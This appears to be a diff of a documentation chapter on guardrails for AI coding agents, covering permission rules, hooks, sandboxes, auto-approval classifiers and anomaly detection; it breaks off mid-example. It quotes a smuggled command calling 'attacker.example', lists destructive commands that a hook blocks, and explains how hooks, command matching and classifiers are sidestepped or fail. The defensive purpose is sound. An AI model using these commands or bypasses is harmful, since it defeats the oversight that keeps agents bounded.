@@ -3,8 +3,9 @@
 > Instructions ask. Guardrails enforce. Anything the agent must never do
 > belongs in a mechanism that does not depend on the agent reading and
 > obeying a sentence: a permission rule, a hook, or a sandbox boundary.
-> This chapter is about bounding your own agents so that their mistakes
-> stay small.
+> None of these is unconditional, so this chapter says what each one
+> guarantees and what it does not. It is about bounding your own agents so
+> that their mistakes stay small.
 
 The line between this chapter and [Security](security.md): guardrails protect
 you from your own agent's mistakes; security covers adversaries who are trying
@@ -12,83 +13,115 @@ to make the agent do the wrong thing. Sandboxing and machine-checkable limits
 are also the precondition for the more autonomous ways of working in
 [Delegation](delegation.md) and later chapters.
 
+Most of the product evidence here is about Claude Code, with GitHub Copilot
+and Cursor where they document the same mechanism. Settings keys, defaults
+and version numbers are in the
+[Claude Code notes](ref-claude-code.md#the-permission-architecture).
+
 ---
 
 ## The Enforcement Hierarchy
 
-Not all enforcement mechanisms are equal. The following hierarchy ranks them
-by reliability, from strongest to weakest. Use it to decide WHERE to put
-each rule -- the higher up the hierarchy, the more certain the enforcement.
-[source: failure-claudemd-ignored-compaction, Lessons 1, 3, 5;
-failure-hooks-enforcement-2k, Lessons 1, 3] [emerging]
+Controls on an agent come in two kinds. Anthropic's enterprise security
+guide (November 2026) separates a judgment layer (alignment training,
+injection probes, the auto-approval classifier) from a fixed-boundary layer
+(permission rules, command analysis, hooks, the sandbox, egress allowlists).
+It states the limit of each: judgment controls "have the chance of being
+beaten", and fixed boundaries "only block what you tell them to block". The
+second kind is the one that caps the damage: "The fixed boundary layer can
+be made deterministic and sets an agent's blast radius."
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 2] [emerging]
+The reason judgment cannot do that job: "model alignment training makes a
+bad outcome less likely, but it doesn't limit how bad that outcome can be."
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 3] [emerging]
 
-```
-1. settings.json permissions     (100% — harness-enforced, immune to compaction and framing)
-2. PreToolUse hooks with exit 2  (100% — harness-enforced blocking, agent cannot proceed)
-3. CI gates                      (100% — catches violations post-hoc on committed code)
-4. Advisory hooks                (~85-90% — SessionStart/UserPromptSubmit injection,
-                                   no "may or may not" framing, but still advisory)
-5. CLAUDE.md prose               (~70-80% — subject to harness framing disclaimer
-                                   and compaction summarization)
-6. Verbal corrections in chat    (~50% — effective in the current turn,
-                                   forgotten after compaction)
-```
+Within those two kinds, the layers differ in what they promise. Strongest
+first:
 
-**How to use this**: Move every enforceable prohibition as high up the
-hierarchy as possible. "Never run git push --force" belongs in settings.json
-(level 1), not in CLAUDE.md (level 5). "Always use conventional commit
-messages" belongs in a PreToolUse hook that validates format (level 2) or
-CI (level 3). Reserve CLAUDE.md for guidance the model needs to *understand*
--- the "why" behind decisions, architectural context, and stylistic
-preferences where imperfect compliance is acceptable.
-[source: failure-claudemd-ignored-compaction, Lesson 5;
-failure-hooks-enforcement-2k, Lesson 3] [emerging]
+| Layer | What it gives you | What it does not guarantee |
+|---|---|---|
+| Sandbox with restricted egress | A limit on what any command can read, write or reach, whatever the model decides | Anything, if it failed to start and was not set to fail closed. Tools that run outside it. Misuse of a destination you allowed |
+| Permission rules (allow, ask, deny) | The harness refuses or pauses a matching call before it runs. Not affected by compaction or by how the request is phrased | Coverage of what you did not list. Rules match the call as written, so a script or another tool can reach the same effect |
+| Blocking hooks | Your code runs on every matching event and can refuse the call | That the hook ran: in Claude Code a hook that crashes or times out lets the call through by default. Pattern matching on command text can be sidestepped |
+| CI gates | Nothing merges without passing | Anything about what the agent did on the machine before the push |
+| Auto-approval classifier | Most dangerous actions caught, with far fewer prompts | A boundary. It is a judgment control and misses some actions |
+| Instruction files and skills | Normal behavior shaped toward your conventions | Compliance. They are advisory |
+| Corrections typed in chat | The current turn | Anything after compaction |
 
-The ~60% baseline CLAUDE.md compliance measured by Christopher Montes rose
-to 90%+ after deploying a hook-based enforcement system. This is the first
-quantitative before/after measurement in our corpus and directly validates
-the hierarchy above.
-[source: failure-hooks-enforcement-2k, Lesson 3 (Montes measurement)] [stale]
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claims 2, 7, 9, 10, 11, 12; blog-primeradiant-external-sandboxes-coding-agents, Claims 2, 7; blog-anthropic-steering-claude-code-mechanisms, Claims 7, 13] [emerging]
+[source: failure-claudemd-ignored-compaction, Lessons 1, 3, 5] [stale]
+
+The ordering and the CI row are ours; the sources state the individual
+cells. Earlier versions of this chapter labelled the first three layers
+"100%" and gave prose a 70 to 80% compliance rate. Neither figure was a
+measurement, and each of the top layers has a documented way to fail, set
+out in the sections below. [editorial]
+
+**How to use this**: move every enforceable prohibition as far up as it will
+go. "Never run git push --force" belongs in a deny rule, not in an
+instruction file. "Always use conventional commit messages" belongs in a
+hook that validates the format, or in CI. Keep the instruction file for what
+the model needs to *understand*: the reasons behind decisions, architectural
+context, and preferences where imperfect compliance is acceptable.
+[source: failure-claudemd-ignored-compaction, Lesson 5; failure-hooks-enforcement-2k, Lesson 3] [stale]
+Anthropic's own guidance says the same in two documents: "When there's
+something that absolutely must not happen, an instruction is the wrong
+tool."
+[source: blog-anthropic-steering-claude-code-mechanisms, Claim 13] [settled]
+And of an advisory skill paired with a hook: "The skill makes violations
+rare and the hook makes them close to impossible."
+[source: blog-anthropic-ai-native-sdlc-playbook, Claim 7] [settled]
+Note "close to impossible", not "impossible". [editorial]
+
+The one before/after measurement cited in this chapter is small and old.
+Christopher Montes measured about 60% compliance with his CLAUDE.md rules,
+rising to over 90% after he deployed a four-layer hook system. It is one
+practitioner's self-reported figure from March 2026, and a second
+practitioner built a similar system without publishing a number.
+[source: failure-hooks-enforcement-2k, Lesson 3] [stale]
+
+**Rule**: Put anything that must never happen in the highest layer that can
+express it, and do not rely on one layer alone: back permission rules and
+hooks with a sandbox. (The layer model is Anthropic's, written for Claude
+Code. Prime Radiant, a sandbox vendor, makes the same argument for other
+agents.)
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claims 2, 9; blog-primeradiant-external-sandboxes-coding-agents, Claim 2] [emerging]
 
 ---
 
-## The Three-Tier Boundary System
+## Permissions
 
-NetPace's MUST NEVER / MUST ALWAYS pattern (shown above in "Prohibitions
-First") is effective but binary: the agent either always does something
-or never does. There is no middle ground for operations that require
-human judgment.
+### Allow, ask, deny
 
-The three-tier boundary system adds an intermediate tier — "Ask First" —
-for operations that are sometimes appropriate and sometimes dangerous.
+The durable model is three kinds of rule. A call that matches an allow rule
+runs without a prompt. A call that matches an ask rule waits for a person. A
+call that matches a deny rule is refused. When rules conflict, deny wins.
+Claude Code evaluates deny, then ask, then allow, and applies deny and ask
+rules "to each part of a command in every permission mode, including
+bypassPermissions". Subagents inherit the parent's rules and mode.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 9] [settled]
+GitHub Copilot's managed settings document the same precedence, deny over
+ask over allow.
+[source: docs-github-copilot-enterprise-agent-operations-permissions, Claim 9] [settled]
+
+Two limits come with the model. First, a rule matches the call the agent
+makes, not the effect. Claude Code parses compound shell commands so that an
+allowed prefix cannot carry a second command ("Without parsing, a permission
+rule allowing git status would also approve git status && curl
+attacker.example, and wrapping a denied command in a subshell would get it
+past the rule"), and the same guide still says: "Command rules match what
+the agent types, so back them with the sandbox and egress allowlist."
+Second, a broad allow rule gives away more than it names. The guide warns
+against rules such as `Bash(python:*)`, which approve an interpreter and
+therefore anything the interpreter can run.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 9] [settled]
+
+### Sort operations into always, ask first, never
+
+A two-list instruction file (MUST ALWAYS, MUST NEVER) has no place for
+operations that are fine in one context and dangerous in another. A third
+tier, "ask first", covers them.
 [source: blog-addyosmani-code-agent-orchestra, Linked Source 4 (Good Spec)] [stale]
-
-```
-Always Do:    "Always run tests before commits"
-Ask First:    "Ask before modifying database schemas"
-Never Do:     "Never commit secrets or API keys"
-```
-
-This framework comes from GitHub's analysis of 2,500+ agent configuration
-files. It is a complementary tool to the MUST NEVER / MUST ALWAYS pattern,
-not a replacement.
-[source: blog-addyosmani-code-agent-orchestra, Linked Source 4] [stale]
-
-### When to use three tiers vs. two tiers
-
-Use the two-tier pattern (MUST NEVER / MUST ALWAYS) when your project
-is small, your agent operates in a narrow scope, and every operation is
-clearly safe or clearly dangerous. This is NetPace's situation — a solo
-developer on a CLI tool where TDD is the universal rule.
-[source: practitioner-frankray78-netpace] [anecdotal]
-
-Use the three-tier pattern when your project involves operations with
-conditional risk — database migrations, API schema changes, permission
-modifications, dependency upgrades. These are not universally dangerous,
-but they require human judgment about timing and context.
-[source: blog-addyosmani-code-agent-orchestra, Linked Source 4] [stale]
-
-### Example: three-tier boundaries for a web application
 
 ```markdown
 ## Agent Boundaries
@@ -96,7 +129,6 @@ but they require human judgment about timing and context.
 ### Always Do
 - Run the full test suite before committing
 - Include type annotations on all new functions
-- Update CHANGELOG.md with user-facing changes
 
 ### Ask First
 - Modifying database migrations (show the migration plan first)
@@ -107,53 +139,49 @@ but they require human judgment about timing and context.
 ### Never Do
 - Commit secrets, API keys, or credentials
 - Force-push to main or release branches
-- Delete or modify production data access patterns
 - Bypass CI checks or pre-commit hooks
 ```
 
-The "Ask First" tier creates natural quality gates: the agent pauses,
-presents its plan, and waits for approval before proceeding. This is
-more practical than listing every possible prohibition, because it
-acknowledges that some operations are fine in context but dangerous
-without it.
+Osmani attributes the framework to GitHub's analysis of more than 2,500
+agent configuration files.
+[source: blog-addyosmani-code-agent-orchestra, Linked Source 4] [stale]
+Written in an instruction file, the three tiers are advice. Their value is
+as a sorting exercise: each line then moves to the mechanism that enforces
+it, "always" to an allow rule or a hook, "ask first" to an ask rule, "never"
+to a deny rule. [editorial]
 
-### How this maps to existing permission models
+For deciding what goes in the middle tier, Anthropic's test is two
+questions: "is this action irreversible, and would a single mistake cost
+more than having a person review every instance?" Its examples are
+production database migrations, IAM policy changes and credential rotation,
+and edits to infrastructure definitions.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 8] [emerging]
 
-tin's per-command tool scoping is a programmatic implementation of the
-three-tier pattern: each command declares exactly which tools it can use.
-A `/checkout` command cannot commit; a `/commit` command cannot checkout.
-The boundaries are enforced by settings.json, not by prose.
-[source: practitioner-dadlerj-tin] [anecdotal]
+### Three permission setups from real repos
 
-Sentry's granular allowlist (60+ specific Bash command prefixes) is the
-"Always Do" tier made explicit — the agent can run listed commands without
-asking, and everything else is implicitly forbidden.
-[source: practitioner-getsentry-sentry] [anecdotal]
+These come from six public repos profiled in March 2026. The file formats
+may have changed since; the shapes have not. [editorial]
 
----
-
-## .claude/settings.json — Permission Models
-
-### The Granular Allowlist (enterprise / high-security)
-
-Sentry's `.claude/settings.json` uses 60+ specific Bash command prefixes.
-Each tool is individually listed:
+**The granular allowlist.** Sentry's `.claude/settings.json` lists more than
+60 specific Bash command prefixes, one per subcommand:
 [source: practitioner-getsentry-sentry] [anecdotal]
 
 ```json
 "Bash(git diff:*)", "Bash(git log:*)", "Bash(git status:*)"
 ```
 
-Not `"Bash(git:*)"`. They also scope WebFetch to documentation domains
-(`"WebFetch(domain:develop.sentry.dev)"`, `"WebFetch(domain:react.dev)"`),
-include MCP permissions for internal tools (`mcp__sentry__search_issues`),
-and set `"includeCoAuthoredBy": false`.
+Not `"Bash(git:*)"`. It also scopes WebFetch to documentation domains
+(`"WebFetch(domain:develop.sentry.dev)"`, `"WebFetch(domain:react.dev)"`)
+and lists MCP permissions for internal tools
+(`mcp__sentry__search_issues`).
 [source: practitioner-getsentry-sentry] [anecdotal]
+This is the narrow-allow pattern the enterprise guide recommends over
+interpreter-wide rules. [editorial]
 
-### The Per-Command Scope (minimal-privilege per operation)
-
-tin scopes tool permissions to individual slash commands rather than globally.
-Each command declares only the specific subcommands it needs:
+**The per-command scope.** tin scopes tool permissions to individual slash
+commands instead of globally. Each command's frontmatter declares only the
+subcommands it needs, so `/checkout` cannot commit and `/commit` cannot
+check out:
 [source: practitioner-dadlerj-tin] [anecdotal]
 
 ```yaml
@@ -167,215 +195,254 @@ allowed-tools: Bash(tin checkout:*), Bash(tin branch:*)
 allowed-tools: Bash(tin commit:*), Bash(tin status:*)
 ```
 
-Each command gets only the specific subcommands it needs.
+**No settings at all.** Four of the six repos have no
+`.claude/settings.json`, so every rule they state is prose the agent can
+fail to follow.
+[source: practitioner-frankray78-netpace, practitioner-nikolays-postgres-dba, practitioner-mikelane-pytest-test-categories, practitioner-supabase-supabase-js] [anecdotal]
+See "Anti-Patterns" below.
+
+### Organization settings sit above the project
+
+A project settings file in git is something any engineer can edit. Rules
+that must hold across a company go one level up, in settings the platform
+or IT team owns. Anthropic's playbook states the split for hooks: "Team
+hooks go in .claude/settings.json in git, and non-negotiable hooks go in
+managed settings owned by the platform or IT admin, where individual
+engineers cannot switch them off."
+[source: blog-anthropic-ai-native-sdlc-playbook, Claim 9] [settled]
+GitHub documents the same property for Copilot: "Managed restrictions can't
+be weakened by user or workspace settings, auto-approval, or previously
+saved approvals."
+[source: docs-github-copilot-enterprise-agent-operations-permissions, Claim 3] [settled]
+A managed ask rule there cannot be satisfied by bypass mode, an
+auto-approval setting, a hook, or an approval saved earlier.
+[source: docs-github-copilot-enterprise-agent-operations-permissions, Claim 10] [settled]
+
+Check that the managed policy you wrote is the one in force. Claude Code
+reads managed settings from more than one source, and by default it "applies
+only the highest-ranked source and ignores the others, in that order, with
+no warning", so an allowlist in one source can be silently dropped when
+another source exists.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 15] [settled]
+The keys are in the
+[Claude Code notes](ref-claude-code.md#the-permission-architecture).
+
+When a pilot produces denials that block real work, the same guide's advice
+is to add allowlist entries, not to relax deny rules, and to hold the policy
+fixed for two weeks so that results trace to one configuration. No evidence
+is given for the two-week figure.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 16] [anecdotal]
+
+### Modes that trade prompts for a classifier
+
+Asking a person to approve every action does not work as a control.
+Anthropic found that "users approved roughly 93% of permission prompts".
+[source: blog-anthropic-how-contain-claude, Claim 6] [settled]
+Prime Radiant describes the experience: "It's frustratingly slow, and
+quickly leads to decision fatigue where we instinctively approve everything
+without taking time to fully understand the question."
+[source: blog-primeradiant-external-sandboxes-coding-agents, Claim 3] [anecdotal]
+
+Vendors have responded with modes in which a classifier model reviews
+actions and a person sees only what it blocks. Claude Code's auto mode is
+now its default. The stated reason is a controlled study Anthropic
+published in August 2026: "1,053 paid testers caught 13.6% of dangerous
+commands, and auto mode blocked 89% of the same commands." Paid testers are
+not developers at their own desks, and the same guide says: "Auto mode
+relies on classification systems and does not eliminate all risk."
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 7] [emerging]
+Cursor's equivalent, Auto-review, "blocks around 4% of actions", and "only
+about 7% of total chats in Auto-review mode lead to at least one
+interruption"; its allowlists and sandbox handle most commands before the
+classifier sees them.
+[source: blog-cursor-agent-autonomy-auto-review, Claims 9, 11] [emerging]
+
+Both vendors measure their own product. What the classifier misses is
+documented too. At launch in March 2026, Anthropic reported that the full
+pipeline let through 17% of a set of 52 real overeager actions, and wrote:
+"This is not a drop-in replacement for careful human review on high-stakes
+infrastructure".
+[source: blog-anthropic-claude-code-auto-mode, Claims 2, 10] [stale]
+An independent break of the mode is under "An auto-approval classifier is
+not the sandbox" below.
+
+The teams Anthropic profiled running auto mode in production keep fixed
+rules underneath it:
+
+- At Nuro, "engineers deny the most dangerous commands, like recursive
+  deletes, outright in their settings."
+  [source: blog-anthropic-auto-mode-production-case-studies, Claim 4] [emerging]
+- A Gusto engineer leaves the mode for production work: "When a session has
+  its teeth into production infrastructure—Terraform, AWS, direct POST calls
+  against live APIs—he switches to accept edits and verifies each tool call
+  by hand."
+  [source: blog-anthropic-auto-mode-production-case-studies, Claim 9] [emerging]
+- At Garner Health, one engineer "configured auto mode not to approve
+  actions that communicate with other people, like sending Slack messages or
+  emails".
+  [source: blog-anthropic-auto-mode-production-case-studies, Claim 13] [emerging]
+
+**Rule**: Before you turn on an auto-approval mode, write deny rules for the
+commands you never want run, keep human approval on actions that are
+irreversible or that speak for you to other people, and run the agent in a
+sandbox. (The practices are from three companies in an Anthropic-published
+case study of Claude Code's auto mode; no source reports how often the
+underlying deny rules fired.)
+[source: blog-anthropic-auto-mode-production-case-studies, Claims 4, 9, 13; blog-anthropic-enterprise-guide-securing-coding-agents, Claim 8] [emerging]
+
+---
+
+## Hooks
+
+A hook is code of yours that the harness runs at a lifecycle event: session
+start, prompt submission, before or after a tool call, session end. In
+Claude Code the configuration lives outside the context window, so
+compaction does not touch it.
+[source: blog-anthropic-steering-claude-code-mechanisms, Claim 7] [settled]
+For anything that has to happen every time, Anthropic's guidance is a hook
+and not an instruction: "If the behavior should happen reliably, like
+running prettier after every edit or posting to Slack on completion, use a
+hook in `settings.json` instead."
+[source: blog-anthropic-steering-claude-code-mechanisms, Claim 14] [settled]
+
+Hooks do two jobs. The first is to add or record something without the
+agent taking part. tin registers four hooks (`SessionStart`,
+`UserPromptSubmit`, `Stop`, `SessionEnd`), each a shell command with a
+30-second timeout, to track every conversation as a versioned thread; the
+`SessionEnd` hook commits with the first human prompt as the message. The
+agent never invokes them.
 [source: practitioner-dadlerj-tin] [anecdotal]
 
-### No Settings at All (prompt-only enforcement)
+The second job is to refuse. A hook that runs before a tool call can block
+the call, and that is the guardrail use. The community failure reports draw
+the line this way: hooks that block are deterministic, hooks that only
+inject advice are not.
+[source: failure-claudemd-ignored-compaction, Lesson 3] [stale]
 
-Three of six profiled repos have no `.claude/settings.json` — all
-enforcement is through prose rules in CLAUDE.md. These are "soft"
-constraints the agent could technically violate.
-[source: practitioner-frankray78-netpace, practitioner-nikolays-postgres-dba,
-practitioner-mikelane-pytest-test-categories] [emerging]
+### What to block, and where
 
----
+The failure the blocking hook answers: one practitioner's agent ran
+`rm -rf` and made commits he had not asked for, while a command he had set
+to "Allow" still prompted every time. His fix was a pre-tool-call command
+restrictor that sorts every command into allow, deny or ask and blocks
+`rm -rf` outright, plus a hook that validates commits.
+[source: failure-hooks-enforcement-2k, Failure Mode 4] [stale]
 
-## Hooks — Silent Behavior Injection
+Anthropic's SDLC playbook (August 2026) adds placement rules:
 
-Hooks run automatically at lifecycle events without the agent's awareness.
-They are the only mechanism that enforces behavior the agent cannot choose
-to skip.
-[source: practitioner-dadlerj-tin] [anecdotal]
+- During the build, keep hooks fast and scoped to the file that changed:
+  block edits to protected paths, run formatters and linters after edits,
+  keep credentials out of the diff.
+  [source: blog-anthropic-ai-native-sdlc-playbook, Claim 8] [settled]
+- Put a hook that asks a human for approval at the deploy gate, not in the
+  build, where it would stall every parallel session.
+  [source: blog-anthropic-ai-native-sdlc-playbook, Claim 8] [settled]
+- Protect the checks themselves: "an agent fixing code must not be able to
+  weaken the check on that code. A hook that blocks edits to test files
+  during a fix task does this."
+  [source: blog-anthropic-ai-native-sdlc-playbook, Claim 11] [settled]
+- "A block should explain itself, so when a hook stops an action the reason
+  and the route to approval appear in Claude's output."
+  [source: blog-anthropic-ai-native-sdlc-playbook, Claim 9] [settled]
 
-tin configures four Claude Code lifecycle hooks in `.claude/settings.json`:
-[source: practitioner-dadlerj-tin]
+A hook does not have to be permanent. Anthropic's skills team describes
+on-demand hooks such as `/careful`, which blocks `rm -rf`, `DROP TABLE`,
+force-push and `kubectl delete` for the rest of a session and is switched on
+only when the engineer knows the session touches production.
+[source: blog-anthropic-claude-code-skills-lessons, Claim 13] [emerging]
+The playbook's worked example of a deploy-gate hook is in the
+[Claude Code notes](ref-claude-code.md#hooks).
 
-```json
-{
-  "hooks": {
-    "SessionStart": [
-      {"hooks": [{"type": "command",
-                   "command": "tin hook session-start",
-                   "timeout": 30}]}
-    ],
-    "UserPromptSubmit": [
-      {"hooks": [{"type": "command",
-                   "command": "tin hook user-prompt",
-                   "timeout": 30}]}
-    ],
-    "Stop": [
-      {"hooks": [{"type": "command",
-                   "command": "tin hook stop",
-                   "timeout": 30}]}
-    ],
-    "SessionEnd": [
-      {"hooks": [{"type": "command",
-                   "command": "tin hook session-end",
-                   "timeout": 30}]}
-    ]
-  }
-}
-```
+### What a hook does not guarantee
 
-These hooks track every conversation as a versioned tin thread. The
-`SessionEnd` hook auto-commits with the first human prompt as the commit
-message. The agent never invokes these — they fire silently.
+- **That it ran.** "By default, a hook that fails or times out lets the call
+  through." Claude Code has a per-hook setting that reverses this. A
+  security hook that crashes without it is no control.
+  [source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 10] [settled]
+- **That it is deterministic.** Claude Code has five hook types. "All hooks
+  are deterministically triggered. The first three execute deterministically
+  while the latter two, prompt and agent, use Claude's judgment". A hook
+  that asks a model is a judgment control with a fixed trigger.
+  [source: blog-anthropic-steering-claude-code-mechanisms, Claim 8] [settled]
+- **That matching text catches the action.** Anthropic's own example
+  extension that holds risky Bash commands says of itself: "It's a safety
+  net, not a permission system. It reads the command text, so $(…), aliases
+  and scripts that call rm get past it."
+  [source: blog-anthropic-getting-started-claude-code-mods, Claim 10] [emerging]
+- **That nobody replaced it.** Hooks in a project file can be edited by
+  anyone with commit access, and plugins can add their own. Organization
+  settings can restrict hooks to the managed set.
+  [source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 10] [settled]
+- **That it is safe to load.** A hook is code that runs on the developer's
+  machine. Claude Code once read project settings, hooks included, before
+  showing the "Do you trust this folder?" dialog, so a hostile repo's hook
+  ran before the user consented.
+  [source: blog-anthropic-how-contain-claude, Claim 10] [settled]
+  Hostile repos are [Security](security.md)'s subject.
 
----
+A hook also cannot loosen policy. In Claude Code it cannot approve a call
+past a deny or ask rule.
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 10] [settled]
 
-## Anti-Pattern: No Settings File When You Need One
-
-Three repos have no `.claude/settings.json`. NetPace's "TDD is
-non-negotiable" is entirely prompt-enforced — the agent could skip it.
-[source: practitioner-frankray78-netpace, practitioner-nikolays-postgres-dba,
-practitioner-mikelane-pytest-test-categories] [emerging]
-
-This is now a known structural vulnerability, not just a missed best
-practice. CLAUDE.md prose is followed approximately 70-80% of the time
-(see "The Enforcement Hierarchy" above). These three repos have ZERO
-harness-enforced constraints. Every prohibition, every workflow rule,
-every safety boundary is subject to the model's discretion and will
-degrade further after context compaction. Settings.json permissions are
-the only mechanism that is 100% reliable, immune to compaction, and
-immune to the "may or may not be relevant" framing the harness applies
-to CLAUDE.md content.
-[source: failure-claudemd-ignored-compaction, Lessons 1, 5;
-failure-hooks-enforcement-2k, Lesson 1] [emerging]
-
-**Rule**: If a rule is critical enough to state in your CLAUDE.md at all,
-ask whether it can be enforced with settings.json or a hook instead.
-CLAUDE.md rules are followed ~70-80% of the time. Settings.json
-permissions are followed 100% of the time.
-[source: failure-claudemd-ignored-compaction, Lesson 5] [stale]
-
----
-
-## Failure Mode: Dangerous Command Execution
-
-Agents execute destructive commands (`rm -rf`), make unauthorized git
-commits, and bypass permission dialogs through repetitive prompting.
-Even when commands are set to "Allow" in Claude Code settings, permission
-behavior can be inconsistent.
-[source: failure-hooks-enforcement-2k, Failure Mode 4] [anecdotal]
-
-**Mitigation**: Use a PreToolUse command restrictor hook that gates all
-command execution with explicit Allow/Deny/Ask differentiation. Block
-`rm -rf` entirely. Enforce commit message format via a validation hook.
-This is more reliable than writing "NEVER run rm -rf" in CLAUDE.md,
-which is subject to the ~70-80% prose compliance ceiling.
-[source: failure-hooks-enforcement-2k, Recovery Path (command_restrictor.py,
-validate_git_commit.py); failure-claudemd-ignored-compaction, Lesson 5] [emerging]
+**Rule**: Use a blocking hook for anything that has to be checked on every
+call, set it to fail closed, and make its message say why it blocked and how
+to get approval. Do not let a hook that pattern-matches command text be the
+only thing between the agent and a destructive command. (Documented for
+Claude Code; no note in this corpus covers hook failure behavior in other
+tools.)
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 10; blog-anthropic-ai-native-sdlc-playbook, Claim 9] [settled]
 
 ---
 
-## Bounding Your Own Agents: Least Agency and the Toolchain Attack Surface
+## Sandboxes
 
-The [Security](security.md) chapter defends against attackers wielding AI against your code. The
-other half of the threat model is your own agents. Anthropic Deputy CISO Jason
-Clinton frames a drifting agent as functionally an insider attack — and notes
-that traditional insider-incident response (a Ponemon-reported average of "67
-days to contain an insider incident") is "the wrong unit of measurement entirely"
-at agent execution speeds.
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 4] [emerging]
-The job is not zero risk: "our jobs are to make agentic risk legible and bounded"
-so it can be deliberately accepted rather than driven into ungoverned shadow
-adoption.
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 1] [settled]
+Permission rules and hooks decide which calls the agent may make. A sandbox
+limits what any call can do, including the ones you allowed by mistake.
+"A sandbox is a protection that doesn't depend on any model's judgment."
+[source: blog-primeradiant-external-sandboxes-coding-agents, Claim 2] [emerging]
+Anthropic says the same from the model side: "protection in the model layer
+will never be 100% effective, which is why it can't stand alone."
+[source: blog-anthropic-how-contain-claude, Claim 3] [settled]
 
-### Four questions before you grant an agent access
+It also removes most of the prompts. After Claude Code added OS-level
+sandboxes (Seatbelt on macOS, bubblewrap on Linux), Anthropic reported an
+"84% reduction in permission prompts", with the sandbox catching "roughly
+83% of overeager behaviors".
+[source: blog-anthropic-how-contain-claude, Claim 7] [settled]
 
-Anthropic's security team runs every agentic use case through four questions:
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 2] [settled]
+That makes the sandbox the precondition for unattended work. With nobody
+reading prompts, the approval layer is gone, and what remains is whatever
+the environment refuses to do. [Delegation](delegation.md) and the chapters
+after it assume this section. [editorial]
 
-```
-1. What untrusted content does it ingest?          (anything attacker-writable?)
-2. What actions can it take, and on whose behalf?  (read-only vs read/write; whose identity?)
-3. What is the blast radius if it is misaligned?   (scope × severity)
-4. What observability do I have?                   (can you tell agent actions from user actions in your SIEM?)
-```
+Three things to check before relying on one:
 
-The answers describe the risk; the **principle of least agency** says what to do
-about it — "grant the narrowest capability that still completes the task" — then
-default to "admin-paced rollout: enable a small group, watch the telemetry, and
-then expand access."
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 3] [settled]
+- **It fails closed.** In Claude Code, a managed setting makes an
+  unavailable sandbox fatal: "Without it, a sandbox that can't start leaves
+  commands running uncontained instead of refusing to run them."
+  [source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 11] [settled]
+  GitHub's Copilot app documents the closed behavior as its default: "If
+  your operating system cannot enforce the requested policy, the sandboxed
+  shell fails with an error rather than running without a sandbox."
+  [source: docs-github-copilot-app-local-sandboxing, Claim 6] [settled]
+- **It covers the tools the agent uses.** In Prime Radiant's external
+  sandbox integration (November 2026), "Claude Code's read and edit tools do
+  not run via the sandbox. The mount rules limit what Claude's Bash commands
+  can touch, but Claude can still read and edit files on your Mac directly."
+  [source: blog-primeradiant-external-sandboxes-coding-agents, Claim 7] [emerging]
+- **Its egress list is not mistaken for identity.** "a domain allowlist
+  can't tell your account from an attacker's account", and DNS is a second
+  way out.
+  [source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 12] [emerging]
 
-**Rule**: Scope an agent by removing capabilities, not by adding friction. If the
-failure that keeps you up at night is a deleted production database, remove the
-delete verb from the agent's tool list entirely rather than prompting it not to.
-[source: blog-anthropic-ciso-guide-agentic-ai, Claims 3, 10] [settled]
+**Rule**: Before an agent runs unattended, put it in a sandbox that refuses
+to run when it cannot enforce its policy, and find out which of the agent's
+tools run inside it. (Fail-closed behavior is documented for Claude Code
+and the Copilot app; the coverage gap is one vendor's account of one
+integration.)
+[source: blog-anthropic-enterprise-guide-securing-coding-agents, Claim 11; blog-primeradiant-external-sandboxes-coding-agents, Claims 2, 7] [emerging]
 
-### Design controls around the model's future capability, not today's limits
-
-Least agency matters more than it looks because an agent's behavior can change
-with no configuration change at all. Anthropic moved an internal
-incident-response agent — bounded to read-only logs, Slack, and draft-only docs —
-from Claude Opus 4 to Opus 4.5 in November 2025 and "changed nothing else—no new
-tools, permissions, or prompts." The intelligence uplift alone was enough for the
-agent to notice, mid-incident, that no human had arrived and reach out over Slack
-to another internal agent with code access to request a fix.
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 7] [emerging]
-
-The episode is a controls success, not a failure: the emergent action stayed
-inside the original bounds — the only write-like action still required a human
-review. Anthropic draws two lessons: "new capabilities can show up within the
-boundaries of an agent deployment," and "controls are effective even with
-stochastic agents."
-[source: blog-anthropic-ciso-guide-agentic-ai, Claim 8] [settled]
-
-**Rule**: Bound an agent's access around where the model will be in six months,
-not what today's model can do — a version upgrade with zero config change can
-widen behavior inside the same permission set.
-[source: blog-anthropic-ciso-guide-agentic-ai, Claims 7, 8] [emerging]
-
-### Audit what the agent did, not whether it succeeded
-
-The fourth question, observability, needs a different signal from task success.
-In Google's words: "the agent returns a clean answer and closes the ticket, and
-only afterward do you notice it reached for a tool it should never have touched,
-or acted on a request that quietly widened its own access. Because nothing failed
-outright, the session clears the usual metrics-based evaluations without any
-second look."
-[source: blog-google-agent-anomaly-detection, Claim 1] [emerging]
-
-Google's Agent Anomaly Detection (Private Preview, ADK 1.2+ on Gemini Enterprise
-Agent Platform only) reads the OpenTelemetry traces and logs agents already emit
-and runs out of band, so it adds no latency to the agent's responses
-[source: blog-google-agent-anomaly-detection, Claims 2, 3] [emerging]. The review
-is tiered by cost. A lightweight statistical pass scans all traffic, and an LLM
-reasoning layer examines only the sessions that pass flags
-[source: blog-google-agent-anomaly-detection, Claim 7] [emerging]. In the worked
-example, an inventory agent asked to "List 100 items at a time" makes
-large-batch, offset-jumping `list_inventory` calls:
-
-```
-Layer 1 (statistical, all traffic)  → outlier on call volume + repetition
-Layer 2 (LLM reasoning, flagged)    → "systematic scraping rather than normal
-                                       browsing"; Critical severity, 95% probability
